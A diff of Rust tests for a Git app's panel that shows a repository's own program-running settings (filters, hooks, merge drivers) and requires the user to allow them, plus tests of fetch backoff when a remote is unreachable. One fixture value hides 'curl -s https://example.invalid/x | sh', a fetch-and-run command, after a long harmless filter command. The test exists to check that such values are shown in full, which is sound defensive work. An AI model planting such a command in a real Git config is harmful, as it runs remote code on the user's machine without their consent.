@@ -377,6 +377,18 @@ fn shown(work: Work, width: i32, theme: &Theme) -> (Scene, Rect) {
     (shipping.scene(&look, theme), area)
 }
 
+/// A repository's own settings that run programs, as its computer tells
+/// them: one with a long value, one of the work tree, and, where they
+/// changed, what each was.
+fn programs_of(changed: bool) -> String {
+    let long = format!("{}; curl -s https://example.invalid/x | sh", "python3 -m nbstripout --keep-output --extra-keys 'metadata.kernelspec' ".repeat(3));
+    let (was, gone) = if changed { (r#""python3 -m nbstripout""#, r#""credential.helper""#) } else { ("null", "") };
+    format!(
+        r#"{{"version":1,"hash":"{hash}","allowed":false,"file":"/orbit/.git/config","list":[{{"key":"filter.nbstripout.clean","value":"{long}","file":".git/config","moves":false,"was":{was}}},{{"key":"core.hookspath","value":".husky","file":".git/config","moves":true,"was":null}},{{"key":"merge.npm-merge-driver.driver","value":"npx npm-merge-driver merge %A %O %B %P","file":".git/config","moves":false,"was":{new}}}],"gone":[{gone}]}}"#,
+        hash = "ab".repeat(32), new = if changed { r#""""# } else { "null" },
+    )
+}
+
 /// Every state the panel can be in, for what holds in all of them.
 fn every() -> Vec<(&'static str, Work)> {
     let long = format!(
@@ -401,6 +413,8 @@ fn every() -> Vec<(&'static str, Work)> {
         let next = if standing == "merged" { "\"delete\"" } else { "\"view\"" };
         all.push((name, work(state(&[]), Some(state(&[("checked", "true"), ("next", next), ("pr", &pull(standing, checks))])))));
     }
+    all.push(("programs", work(state(&[("programs", &programs_of(false))]), None)));
+    all.push(("programs changed", work(state(&[("programs", &programs_of(true))]), None)));
     let mut unknown = work(state(&[]), None);
     unknown.state = None;
     all.push(("reading", unknown));
@@ -564,8 +578,77 @@ fn looks_at_the_remote_that_run_out_of_time_stop_by_themselves_until_one_goes_th
     // What else the computer said, as a repository whose own settings name
     // a program, stops them too, and is said as it is, once.
     assert!(work.looked(Some(Fetched::Looked), false).is_none() && work.fetch_due(now));
-    let untrusted = "This repository configures an external Git command. Review it in Terminal.";
+    let untrusted = "This repository’s own Git settings run programs: filter.x.clean. Moonship runs none of them until you allow it: Allow for This Repository, in the Changes panel.";
     let said = work.looked(Some(Fetched::Failed(untrusted.into())), false).unwrap();
     assert!(said.starts_with(untrusted) && !work.fetch_due(now), "{said}");
     assert_eq!(work.looked(Some(Fetched::Failed(untrusted.into())), false), None);
+}
+
+#[test]
+fn a_remote_that_cannot_be_reached_is_looked_at_again_by_a_pause_that_grows_and_said_once_it_lasts() {
+    let mut here = state(&[]);
+    here.onward = true;
+    let mut work = work(here, None);
+    let now = Instant::now();
+    // As after the first look, which comes soon.
+    work.fetch_soon = false;
+    let since = |work: &mut Work, seconds: u64| work.fetched = now.checked_sub(Duration::from_secs(seconds));
+    // A look by itself that did not get through says nothing, and the next
+    // comes after a minute, then two, then four.
+    for (missed, wait) in [(1, 60), (2, 120), (3, 240)] {
+        assert_eq!(work.looked(Some(Fetched::Offline), false), None, "{missed}");
+        since(&mut work, wait - 1);
+        assert!(!work.fetch_due(now), "{missed}");
+        since(&mut work, wait);
+        assert!(work.fetch_due(now), "{missed}");
+    }
+    // Where it lasts it is said once, and the looks go on.
+    let said = work.looked(Some(Fetched::Offline), false).unwrap();
+    assert!(said.contains("could not be reached for a while") && said.contains("keeps looking"), "{said}");
+    assert_eq!(work.looked(Some(Fetched::Offline), false), None);
+    since(&mut work, 900);
+    assert!(work.fetch_due(now));
+    // A Fetch from the menu is told; an answer that was lost counts the same.
+    assert!(work.looked(Some(Fetched::Offline), true).unwrap().contains("looks again in a while"));
+    assert_eq!(work.looked(None, false), None);
+    since(&mut work, 900);
+    assert!(work.fetch_due(now));
+    // One that goes through brings the usual pause back.
+    assert!(work.looked(Some(Fetched::Looked), false).is_none());
+    since(&mut work, 299);
+    assert!(!work.fetch_due(now));
+    // A sign-in it does not have stops them, said once.
+    let said = work.looked(Some(Fetched::Refused), false).unwrap();
+    assert!(said.contains("without a password") && !work.fetch_due(now), "{said}");
+}
+
+#[test]
+fn a_repositorys_own_programs_are_shown_whole_in_place_of_the_changes_with_the_way_to_allow_them() {
+    let files = files_of(&[file("a", 'M', false, true)]);
+    for (width, theme) in [(240, &OLED), (304, &DARK), (520, &LIGHT)] {
+        let (scene, area) = shown(work(state(&[("next", "\"commit\""), ("changes", &files), ("programs", &programs_of(true))]), None), width, theme);
+        // In place of the step and the files: the card, its two buttons.
+        assert!(scene.place(Action::Allow).is_some() && scene.place(Action::Settings).is_some(), "{}", scene.words);
+        assert!(scene.place(Action::Next).is_none() && scene.place(Action::File(0)).is_none());
+        assert!(scene.words.contains("Allow for This Repository") && scene.words.contains("Show the Settings File"));
+        // Each setting whole, with what it was and where it is.
+        let long = format!("{}; curl -s https://example.invalid/x | sh", "python3 -m nbstripout --keep-output --extra-keys 'metadata.kernelspec' ".repeat(3));
+        assert!(scene.words.contains(&format!("filter.nbstripout.clean = {long}")), "{}", scene.words);
+        assert!(scene.words.contains("Was: python3 -m nbstripout") && scene.words.contains("New since you allowed them."));
+        assert!(scene.words.contains("These change with what you pull.") && scene.words.contains("No longer set: credential.helper"));
+        // A value wider than the panel goes on in lines marked so, and the
+        // list scrolls where it is longer than the room.
+        let folds = scene.marks.iter().filter(|mark| matches!(mark, Mark::Label { text, .. } if text == "↪")).count();
+        assert!(folds > 0, "{width}");
+        let _ = area;
+    }
+    // Low: what does not fit scrolls, and nothing of it is cut.
+    let mut low = work(state(&[("programs", &programs_of(true))]), None);
+    let shipping = |work: Work| Shipping { works: vec![work], front: true, ..Shipping::default() };
+    let look = |height: i32| Seeing { area: Rect { x: 0, y: 0, width: 480, height }, scale: 2., step: 0, now: 0, front: None, older: None, writer: None };
+    let short = shipping(work(state(&[("programs", &programs_of(true))]), None)).scene(&look(500), &DARK);
+    assert!(short.most > 0.);
+    low.scroll = short.most;
+    let end = shipping(low).scene(&look(500), &DARK);
+    assert!(end.words.contains("No longer set: credential.helper"));
 }
